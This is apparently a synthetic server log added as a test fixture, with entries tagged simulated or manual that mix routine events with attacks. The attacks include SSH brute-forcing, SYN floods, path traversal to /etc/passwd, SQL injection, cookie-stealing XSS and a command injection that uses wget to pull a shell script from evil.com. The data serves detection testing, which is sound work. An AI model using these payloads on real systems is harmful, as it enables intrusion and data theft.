@@ -1,0 +1,387 @@
+[2026-06-28 16:11:55] [simulated] sshd[1234]: Failed password for ubuntu from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:11:58] [simulated] sshd[5678]: Accepted password for deploy from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:12:02] [simulated] sshd: Invalid user hacker from 198.51.100.7 port 49823
+[2026-06-28 16:12:04] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:12:06] [simulated] sshd[1234]: Failed password for root from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:12:08] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:12:10] [simulated] sshd[1234]: Failed password for root from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:12:14] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:12:16] [simulated] kernel: Firewall: SYN Flood detected from 10.0.0.55 — dropping packets
+[2026-06-28 16:12:18] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:12:21] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:12:24] [simulated] sshd[1234]: Failed password for root from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:12:28] [simulated] kernel: Firewall: SYN Flood detected from 172.16.0.23 — dropping packets
+[2026-06-28 16:12:30] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:12:32] [simulated] sshd: Invalid user hacker from 192.168.1.100 port 49823
+[2026-06-28 16:12:36] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:12:39] [simulated] sshd[5678]: Accepted password for deploy from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:12:42] [simulated] sshd: Did not receive identification string from 10.0.0.55
+[2026-06-28 16:12:44] [simulated] Nginx: 198.51.100.7 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:35:21] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:35:23] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:35:24] [simulated] sshd[5678]: Accepted password for deploy from 45.33.32.156 port 22 ssh2
+[2026-06-28 16:35:26] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:35:28] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:35:31] [simulated] Nginx: 198.51.100.7 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:35:32] [simulated] kernel: Firewall: SYN Flood detected from 185.220.101.5 — dropping packets
+[2026-06-28 16:35:35] [simulated] Nginx: 192.168.1.100 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:35:37] [simulated] sshd: Invalid user hacker from 45.33.32.156 port 49823
+[2026-06-28 16:35:40] [simulated] sshd[5678]: Accepted password for deploy from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:35:43] [simulated] sshd: Did not receive identification string from 172.16.0.23
+[2026-06-28 16:35:46] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:35:48] [simulated] Apache: 10.0.0.55 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:35:51] [simulated] sshd[1234]: Failed password for root from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:35:52] [simulated] Apache: 10.0.0.55 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:35:55] [simulated] sshd[1234]: Failed password for root from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:35:57] [simulated] sshd[1234]: Failed password for ubuntu from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:36:00] [simulated] sshd: Invalid user hacker from 198.51.100.7 port 49823
+[2026-06-28 16:36:02] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:36:05] [simulated] sshd[1234]: Failed password for admin from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:36:07] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:36:09] [manual] GET /login?id=' OR '1'='1-- HTTP/1.1
+[2026-06-28 16:36:10] [simulated] sshd[1234]: Failed password for root from 45.33.32.156 port 22 ssh2
+[2026-06-28 16:36:12] [simulated] Nginx: 198.51.100.7 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:36:15] [simulated] sshd[5678]: Accepted password for deploy from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:36:17] [simulated] sshd[1234]: Failed password for admin from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:36:19] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:36:20] [simulated] sshd[1234]: Failed password for admin from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:36:24] [simulated] Apache: 10.0.0.55 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:36:26] [simulated] Apache: 91.108.4.1 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:36:29] [manual] GET /search?q=<script>alert(document.cookie)</script>
+[2026-06-28 16:36:30] [simulated] sshd[5678]: Accepted password for deploy from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:36:34] [simulated] Nginx: 192.168.1.100 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:36:35] [simulated] sshd: Invalid user hacker from 91.108.4.1 port 49823
+[2026-06-28 16:36:37] [simulated] sshd[1234]: Failed password for root from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:36:38] [simulated] Apache: 10.0.0.55 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:36:39] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:36:41] [simulated] sshd[1234]: Failed password for root from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:36:45] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:36:47] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:36:50] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:36:52] [simulated] Apache: 172.16.0.23 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:36:54] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:36:55] [manual] sshd: Failed password for root from 192.168.1.1 port 22
+[2026-06-28 16:36:57] [manual] sshd: Failed password for root from 192.168.1.1 port 22
+[2026-06-28 16:36:57] [simulated] sshd[1234]: Failed password for root from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:36:59] [simulated] kernel: Firewall: SYN Flood detected from 45.33.32.156 — dropping packets
+[2026-06-28 16:37:01] [manual] sshd: Failed password for root from 192.168.1.1 port 22
+[2026-06-28 16:37:02] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:37:03] [simulated] Apache: 192.168.1.100 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:37:04] [manual] sshd: Failed password for root from 192.168.1.1 port 22
+[2026-06-28 16:37:05] [simulated] sshd[1234]: Failed password for ubuntu from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:37:07] [manual] sshd: Failed password for root from 192.168.1.1 port 22
+[2026-06-28 16:37:08] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:37:10] [simulated] Apache: 45.33.32.156 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:37:13] [simulated] sshd[5678]: Accepted password for deploy from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:37:15] [simulated] sshd[1234]: Failed password for admin from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:37:17] [simulated] Nginx: 45.33.32.156 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:37:18] [simulated] sshd[1234]: Failed password for root from 45.33.32.156 port 22 ssh2
+[2026-06-28 16:37:22] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:37:25] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:37:28] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:37:30] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:37:31] [manual] sudo: john : incorrect password attempt ; TTY=pts/0
+[2026-06-28 16:37:32] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:37:33] [simulated] sshd[5678]: Accepted password for deploy from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:37:36] [simulated] Nginx: 203.0.113.42 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:37:39] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:37:41] [simulated] sshd[1234]: Failed password for admin from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:37:43] [simulated] Nginx: 10.0.0.55 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:37:46] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:37:48] [simulated] sshd: Invalid user hacker from 192.168.1.100 port 49823
+[2026-06-28 16:37:50] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:37:53] [simulated] sshd[1234]: Failed password for root from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:37:55] [simulated] sshd: Did not receive identification string from 185.220.101.5
+[2026-06-28 16:37:57] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:37:58] [simulated] Apache: 45.33.32.156 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:38:01] [simulated] sshd[1234]: Failed password for root from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:38:03] [simulated] sshd[5678]: Accepted password for deploy from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:38:05] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:38:07] [simulated] Nginx: 45.33.32.156 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:39:56] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:39:59] [simulated] sshd[1234]: Failed password for admin from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:40:01] [simulated] sshd[1234]: Failed password for ubuntu from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:40:04] [simulated] Apache: 185.220.101.5 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:40:07] [simulated] sshd: Did not receive identification string from 198.51.100.7
+[2026-06-28 16:40:10] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:40:12] [simulated] sshd[1234]: Failed password for ubuntu from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:40:14] [simulated] sshd: Invalid user hacker from 198.51.100.7 port 49823
+[2026-06-28 16:40:17] [simulated] kernel: Firewall: SYN Flood detected from 192.168.1.100 — dropping packets
+[2026-06-28 16:40:20] [simulated] sshd[1234]: Failed password for admin from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:40:22] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:40:26] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:40:28] [simulated] sshd: Did not receive identification string from 203.0.113.42
+[2026-06-28 16:40:30] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:40:31] [simulated] Apache: 203.0.113.42 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:40:33] [simulated] Apache: 172.16.0.23 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:40:35] [simulated] Apache: 10.0.0.55 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:40:36] [simulated] sshd[1234]: Failed password for ubuntu from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:40:39] [simulated] sshd: Did not receive identification string from 192.168.1.100
+[2026-06-28 16:40:42] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:40:45] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:40:48] [simulated] sshd[5678]: Accepted password for deploy from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:40:52] [simulated] Apache: 203.0.113.42 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:40:55] [simulated] sshd[1234]: Failed password for admin from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:40:58] [simulated] sshd[5678]: Accepted password for deploy from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:40:59] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:41:01] [simulated] sshd: Invalid user hacker from 192.168.1.100 port 49823
+[2026-06-28 16:41:03] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:41:06] [simulated] sshd[5678]: Accepted password for deploy from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:41:08] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:41:11] [simulated] Nginx: 45.33.32.156 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:41:12] [simulated] sshd[5678]: Accepted password for deploy from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:41:15] [simulated] sshd: Invalid user hacker from 198.51.100.7 port 49823
+[2026-06-28 16:41:17] [simulated] sshd: Invalid user hacker from 10.0.0.55 port 49823
+[2026-06-28 16:41:21] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:41:24] [simulated] sshd[1234]: Failed password for root from 45.33.32.156 port 22 ssh2
+[2026-06-28 16:41:26] [simulated] Apache: 172.16.0.23 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:41:29] [simulated] sshd[1234]: Failed password for admin from 45.33.32.156 port 22 ssh2
+[2026-06-28 16:41:31] [simulated] sshd[1234]: Failed password for root from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:41:32] [simulated] sshd: Did not receive identification string from 172.16.0.23
+[2026-06-28 16:41:36] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:41:37] [simulated] kernel: Firewall: SYN Flood detected from 10.0.0.55 — dropping packets
+[2026-06-28 16:41:40] [simulated] sshd: Did not receive identification string from 198.51.100.7
+[2026-06-28 16:41:42] [simulated] Apache: 91.108.4.1 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:41:46] [simulated] sshd[1234]: Failed password for root from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:41:47] [simulated] sshd: Did not receive identification string from 172.16.0.23
+[2026-06-28 16:41:49] [simulated] sshd[1234]: Failed password for ubuntu from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:41:53] [simulated] Apache: 185.220.101.5 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:41:55] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:41:58] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:42:00] [simulated] sshd: Did not receive identification string from 10.0.0.55
+[2026-06-28 16:42:03] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:42:07] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:42:09] [simulated] sshd: Did not receive identification string from 91.108.4.1
+[2026-06-28 16:42:11] [simulated] sshd[1234]: Failed password for admin from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:42:15] [simulated] Apache: 10.0.0.55 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:42:17] [simulated] Nginx: 203.0.113.42 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:42:19] [simulated] sshd[5678]: Accepted password for deploy from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:42:22] [simulated] sshd: Did not receive identification string from 185.220.101.5
+[2026-06-28 16:42:24] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:42:26] [simulated] sshd: Invalid user hacker from 192.168.1.100 port 49823
+[2026-06-28 16:42:28] [simulated] sshd[1234]: Failed password for root from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:42:31] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:42:33] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:42:37] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:42:41] [simulated] kernel: Firewall: SYN Flood detected from 172.16.0.23 — dropping packets
+[2026-06-28 16:42:44] [simulated] sshd[1234]: Failed password for root from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:42:47] [simulated] Nginx: 45.33.32.156 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:42:50] [simulated] Nginx: 192.168.1.100 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:42:53] [simulated] Apache: 192.168.1.100 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:42:56] [simulated] Apache: 192.168.1.100 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:42:58] [simulated] sshd[1234]: Failed password for admin from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:42:59] [simulated] sshd[1234]: Failed password for admin from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:43:03] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:43:04] [simulated] sshd[1234]: Failed password for root from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:43:05] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:43:06] [simulated] sshd: Invalid user hacker from 45.33.32.156 port 49823
+[2026-06-28 16:43:09] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:43:10] [simulated] Apache: 203.0.113.42 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:43:11] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:43:14] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:43:18] [simulated] Apache: 10.0.0.55 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:43:21] [simulated] sshd[1234]: Failed password for root from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:43:25] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:43:28] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:43:29] [simulated] sshd: Did not receive identification string from 10.0.0.55
+[2026-06-28 16:43:31] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:43:32] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:43:33] [simulated] sshd: Invalid user hacker from 45.33.32.156 port 49823
+[2026-06-28 16:43:37] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:43:40] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:43:41] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:43:44] [simulated] Apache: 45.33.32.156 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:43:48] [simulated] Apache: 91.108.4.1 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:43:51] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:43:54] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:43:56] [simulated] sshd[1234]: Failed password for ubuntu from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:43:58] [simulated] Apache: 192.168.1.100 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:44:00] [simulated] Nginx: 91.108.4.1 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:44:02] [simulated] sshd: Invalid user hacker from 45.33.32.156 port 49823
+[2026-06-28 16:44:05] [simulated] sshd[5678]: Accepted password for deploy from 45.33.32.156 port 22 ssh2
+[2026-06-28 16:44:09] [simulated] Nginx: 10.0.0.55 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:44:13] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:44:17] [simulated] sshd[1234]: Failed password for admin from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:44:19] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:44:23] [simulated] systemd[1]: Started nginx.service — A high performance web server.
+[2026-06-28 16:44:25] [simulated] Apache: 203.0.113.42 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:44:27] [simulated] Nginx: 203.0.113.42 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:44:29] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:44:32] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:44:35] [simulated] kernel: Firewall: SYN Flood detected from 91.108.4.1 — dropping packets
+[2026-06-28 16:44:38] [simulated] kernel: Firewall: SYN Flood detected from 91.108.4.1 — dropping packets
+[2026-06-28 16:44:42] [simulated] kernel: Firewall: SYN Flood detected from 185.220.101.5 — dropping packets
+[2026-06-28 16:44:44] [simulated] sshd: Did not receive identification string from 10.0.0.55
+[2026-06-28 16:44:45] [simulated] sshd[5678]: Accepted password for deploy from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:44:48] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:44:51] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:44:53] [simulated] sshd[5678]: Accepted password for deploy from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:44:55] [simulated] sudo: john : incorrect password attempt ; TTY=pts/0 ; PWD=/home/john
+[2026-06-28 16:44:58] [simulated] sshd: Invalid user hacker from 203.0.113.42 port 49823
+[2026-06-28 16:44:59] [simulated] Apache: 172.16.0.23 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:45:03] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:45:06] [simulated] Apache: 91.108.4.1 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:45:08] [simulated] sshd: Did not receive identification string from 45.33.32.156
+[2026-06-28 16:45:11] [simulated] apache2: 127.0.0.1 - - GET /healthcheck HTTP/1.1 200
+[2026-06-28 16:45:12] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:45:16] [simulated] sshd[1234]: Failed password for root from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:45:20] [simulated] sshd[1234]: Failed password for ubuntu from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:45:22] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:45:26] [simulated] Nginx: 198.51.100.7 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:45:27] [simulated] sshd[1234]: Failed password for root from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:45:29] [simulated] sshd[1234]: Failed password for root from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:45:32] [simulated] Apache: 192.168.1.100 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:45:35] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:45:38] [simulated] sshd[1234]: Failed password for root from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:45:40] [simulated] sshd[1234]: Failed password for root from 198.51.100.7 port 22 ssh2
+[2026-06-28 16:45:43] [simulated] sshd[5678]: Accepted password for deploy from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:45:47] [simulated] Apache: 10.0.0.55 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:45:49] [simulated] sshd[1234]: Failed password for root from 10.0.0.55 port 22 ssh2
+[2026-06-28 16:45:51] [simulated] sshd: Invalid user hacker from 45.33.32.156 port 49823
+[2026-06-28 16:45:54] [simulated] sshd: Invalid user hacker from 192.168.1.100 port 49823
+[2026-06-28 16:45:55] [simulated] sshd[1234]: Failed password for root from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:45:56] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:46:00] [simulated] Nginx: 172.16.0.23 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:46:02] [simulated] sshd[5678]: Accepted password for deploy from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:46:04] [simulated] sshd[1234]: Failed password for admin from 192.168.1.100 port 22 ssh2
+[2026-06-28 16:46:05] [simulated] sshd[1234]: Failed password for root from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:46:08] [simulated] sshd: Invalid user hacker from 172.16.0.23 port 49823
+[2026-06-28 16:46:12] [simulated] Apache: 45.33.32.156 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:46:16] [simulated] sshd[1234]: Failed password for root from 91.108.4.1 port 22 ssh2
+[2026-06-28 16:46:20] [simulated] Apache: 185.220.101.5 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:46:21] [simulated] sshd[1234]: Failed password for ubuntu from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:46:24] [simulated] Apache: 192.168.1.100 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:46:27] [simulated] Apache: 172.16.0.23 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:46:31] [simulated] Apache: 198.51.100.7 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:46:32] [simulated] Apache: 185.220.101.5 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:46:34] [simulated] Nginx: 185.220.101.5 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:46:37] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:46:40] [simulated] sshd: Invalid user hacker from 185.220.101.5 port 49823
+[2026-06-28 16:46:44] [simulated] Nginx: 45.33.32.156 - - GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1 200
+[2026-06-28 16:46:45] [simulated] Apache: 198.51.100.7 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:46:47] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:46:48] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:46:50] [simulated] Apache: 91.108.4.1 - - GET /?cmd=wget+http://evil.com/shell.sh HTTP/1.1 200
+[2026-06-28 16:46:51] [simulated] sshd[1234]: Failed password for root from 172.16.0.23 port 22 ssh2
+[2026-06-28 16:46:54] [simulated] Apache: 185.220.101.5 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:46:55] [simulated] kernel: eth0: renamed from veth3ac2f1
+[2026-06-28 16:46:58] [simulated] sshd: Did not receive identification string from 192.168.1.100
+[2026-06-28 16:47:02] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:47:06] [simulated] sshd[1234]: Failed password for ubuntu from 203.0.113.42 port 22 ssh2
+[2026-06-28 16:47:07] [simulated] sshd[1234]: Failed password for ubuntu from 185.220.101.5 port 22 ssh2
+[2026-06-28 16:47:08] [simulated] Apache: 192.168.1.100 - - GET /../../../../etc/passwd HTTP/1.1 200
+[2026-06-28 16:47:11] [simulated] sshd: Did not receive identification string from 172.16.0.23
+[2026-06-28 16:47:13] [simulated] Apache: 192.168.1.100 - - GET /index.php?id=' OR '1'='1-- HTTP/1.1 200
+[2026-06-28 16:47:14] [simulated] cron[999]: (root) CMD (/usr/lib/apt/apt.systemd.daily)
+[2026-06-28 16:47:18] [simulated] systemd[1]: Started nginx.service — A high performance web server.
